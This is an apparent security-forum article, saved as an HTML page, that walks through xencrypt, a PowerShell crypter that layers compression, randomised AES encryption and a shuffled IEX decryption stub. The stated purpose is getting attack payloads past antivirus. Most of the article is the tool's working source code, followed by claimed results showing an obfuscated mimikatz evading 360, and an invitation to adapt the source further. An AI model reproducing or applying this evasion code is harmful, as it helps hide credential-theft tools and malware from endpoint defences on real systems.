@@ -1,0 +1,275 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>xencrypt工具原理分析及使用</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>xencrypt工具原理分析及使用</h1>
+
+<div class="meta">
+
+作者：Key20
+
+<br>
+
+发布时间：2022-12-08 10:55:44
+
+<br>
+
+浏览：14731
+
+&nbsp;&nbsp;
+
+评论：6
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">xencrypt工具原理分析及使用</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2022-12-08 10:55:44</span>
+<span class="meta_comments"><a href="articles-67988.html#comments">6</a></span>
+                        <span class="meta_author"><a href="members-profile-15597.html" title="Key20" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Key20</a></span>
+                        <span class="meta_eyes">14731</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+我们在攻击过程中，经常会遇到有杀软拦截的情况，对于绕过的方式也不尽相同：有基于黑白名单的，有基于shellloader的，也有基于加密与混淆的。今天介绍一款工具-xencrypt是基于powershell编写的，原理是基于加密与混淆的工具，大家知道现在加密和混淆被杀软检测的狠，其实生存空间越来越难，这个工具主要觉得原来就用过，觉得效果还行，同时工具整体不复杂，可以基于需求自己修改来用。<br>
+工具的整体流程为<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2212/2212081038004e9d5bc15dbf3c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2212/2212081038004e9d5bc15dbf3c.png" class="size-full visible animated" width="281px"></a></div><br>
+源码也是简洁明了，算上注释才200行，不算注释在150行左右：<br>
+1.读取文件<div id="code0"><pre><code>&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;# read<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Write-Output "[*] Reading '$($infile)' ..."<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$codebytes = [System.IO.File]::ReadAllBytes($infile)<br>
+<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for ($i = 1; $i -le $iterations; $i++) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;# Decide on encryption params ahead of time <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;Write-Output "[*] Starting code layer&nbsp;&nbsp;..."<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$paddingmodes = 'PKCS7','ISO10126','ANSIX923','Zeros'<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$paddingmode = $paddingmodes | Get-Random<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$ciphermodes = 'ECB','CBC'<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$ciphermode = $ciphermodes | Get-Random<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$keysizes = 128,192,256<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$keysize = $keysizes | Get-Random<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$compressiontypes = 'Gzip','Deflate'<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$compressiontype = $compressiontypes | Get-Random<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;# compress<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;Write-Output "[*] Compressing ..."<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;[System.IO.MemoryStream] $output = New-Object System.IO.MemoryStream<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($compressiontype -eq "Gzip") {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $compressionStream = New-Object System.IO.Compression.GzipStream $output, ([IO.Compression.CompressionMode]::Compress)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;} elseif ( $compressiontype -eq "Deflate") {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $compressionStream = New-Object System.IO.Compression.DeflateStream $output, ([IO.Compression.CompressionMode]::Compress)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$compressionStream.Write( $codebytes, 0, $codebytes.Length )<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$compressionStream.Close()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$output.Close()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$compressedBytes = $output.ToArray()</code></pre></div>2.压缩<div id="code1"><pre><code>&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Write-Output "[*] Compressing ..."<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;[System.IO.MemoryStream] $output = New-Object System.IO.MemoryStream<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($compressiontype -eq "Gzip") {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $compressionStream = New-Object System.IO.Compression.GzipStream $output, ([IO.Compression.CompressionMode]::Compress)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;} elseif ( $compressiontype -eq "Deflate") {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $compressionStream = New-Object System.IO.Compression.DeflateStream $output, ([IO.Compression.CompressionMode]::Compress)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$compressionStream.Write( $codebytes, 0, $codebytes.Length )<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$compressionStream.Close()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$output.Close()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$compressedBytes = $output.ToArray()</code></pre></div>3.生成秘钥<div id="code2"><pre><code>&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;# generate key<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;Write-Output "[*] Generating encryption key ..."<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$aesManaged = New-Object "System.Security.Cryptography.AesManaged"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($ciphermode -eq 'CBC') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $aesManaged.Mode = [System.Security.Cryptography.CipherMode]::CBC<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;} elseif ($ciphermode -eq 'ECB') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $aesManaged.Mode = [System.Security.Cryptography.CipherMode]::ECB<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($paddingmode -eq 'PKCS7') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $aesManaged.Padding = [System.Security.Cryptography.PaddingMode]::PKCS7<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;} elseif ($paddingmode -eq 'ISO10126') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $aesManaged.Padding = [System.Security.Cryptography.PaddingMode]::ISO10126<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;} elseif ($paddingmode -eq 'ANSIX923') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $aesManaged.Padding = [System.Security.Cryptography.PaddingMode]::ANSIX923<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;} elseif ($paddingmode -eq 'Zeros') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $aesManaged.Padding = [System.Security.Cryptography.PaddingMode]::Zeros<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$aesManaged.BlockSize = 128<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$aesManaged.KeySize = 256<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$aesManaged.GenerateKey()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$b64key = [System.Convert]::ToBase64String($aesManaged.Key)</code></pre></div>4.加密<div id="code3"><pre><code>&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;Write-Output "[*] Encrypting ..."<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$encryptor = $aesManaged.CreateEncryptor()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$encryptedData = $encryptor.TransformFinalBlock($compressedBytes, 0, $compressedBytes.Length);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;[byte[]] $fullData = $aesManaged.IV + $encryptedData<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$aesManaged.Dispose()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$b64encrypted = [System.Convert]::ToBase64String($fullData)</code></pre></div>5.写操作<div id="code4"><pre><code>&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Write-Output "[*] Finalizing code layer ..."<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;# now, randomize the order of any statements that we can to further increase variation<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$stub_template = ''<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives&nbsp;&nbsp;= @()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${2} = [System.Convert]::FromBase64String("{0}")' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${3} = [System.Convert]::FromBase64String("{1}")' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${4} = New-Object "System.Security.Cryptography.AesManaged"' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives_shuffled = $code_alternatives | Sort-Object {Get-Random}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$stub_template += $code_alternatives_shuffled -join ''<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives&nbsp;&nbsp;= @()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${4}.Mode = [System.Security.Cryptography.CipherMode]::'+$ciphermode + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${4}.Padding = [System.Security.Cryptography.PaddingMode]::'+$paddingmode + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${4}.BlockSize = 128' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${4}.KeySize = '+$keysize + "`n" + '${4}.Key = ${3}' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${4}.IV = ${2}[0..15]' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives_shuffled = $code_alternatives | Sort-Object {Get-Random}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$stub_template += $code_alternatives_shuffled -join ''<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives&nbsp;&nbsp;= @()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${6} = New-Object System.IO.MemoryStream(,${4}.CreateDecryptor().TransformFinalBlock(${2},16,${2}.Length-16))' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${7} = New-Object System.IO.MemoryStream' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives_shuffled = $code_alternatives | Sort-Object {Get-Random}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$stub_template += $code_alternatives_shuffled -join ''<br>
+<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if ($compressiontype -eq "Gzip") {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $stub_template += '${5} = New-Object System.IO.Compression.GzipStream ${6}, ([IO.Compression.CompressionMode]::Decompress)'&nbsp; &nbsp; + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;} elseif ( $compressiontype -eq "Deflate") {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $stub_template += '${5} = New-Object System.IO.Compression.DeflateStream ${6}, ([IO.Compression.CompressionMode]::Decompress)' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$stub_template += '${5}.CopyTo(${7})' + "`r`n"<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives&nbsp;&nbsp;= @()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${5}.Close()' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${4}.Dispose()' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${6}.Close()' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives += '${8} = [System.Text.Encoding]::UTF8.GetString(${7}.ToArray())' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code_alternatives_shuffled = $code_alternatives | Sort-Object {Get-Random}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$stub_template += $code_alternatives_shuffled -join ''<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$stub_template += ('Invoke-Expression','IEX' | Get-Random)+'(${8})' + "`r`n"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;# it's ugly, but it beats concatenating each value manually.<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$code = $stub_template -f $b64encrypted, $b64key, (Create-Var), (Create-Var), (Create-Var), (Create-Var), (Create-Var), (Create-Var), (Create-Var), (Create-Var)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$codebytes = [System.Text.Encoding]::UTF8.GetBytes($code)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Write-Output "[*] Writing '$($outfile)' ..."<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;[System.IO.File]::WriteAllText($outfile,$code)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Write-Output "[+] Done!"</code></pre></div>整个流程非常的简洁明了，不满足现有需求的，也可以自己修改源码。<br>
+使用minikataz测试一下效果，未经工具处理的检测结果<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2212/221208103850d829e67acf9979.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2212/221208103850d829e67acf9979.png" class="size-full visible animated" width="480px"></a></div><br>
+使用默认参数的效果<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2212/2212081038c6d663812d481538.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2212/2212081038c6d663812d481538.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2212/2212081038e2fc7d4aefb6ce5d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2212/2212081038e2fc7d4aefb6ce5d.png" class="size-full visible animated" width="480px"></a></div><br>
+经过5次工具处理的结果<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2212/221208103871fab68223adad91.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2212/221208103871fab68223adad91.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2212/2212081038aba6c1a366e59935.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2212/2212081038aba6c1a366e59935.png" class="size-full visible animated" width="480px"></a></div><br>
+觉得效果还可以，毕竟国内常用的360这些还是过了的。项目地址：<a href="https://github.com/the-xentropy/xencrypt" target="_blank">https://github.com/the-xentropy/xencrypt</a> 有更高需要的，可以自己再改改源码<br>
+<br>
+自评TCV=1</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Reverse-articles.html">逆向破解</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-15597.html"><span>Key20</span></a><span class="posts">4篇文章</span><span class="posts">110篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
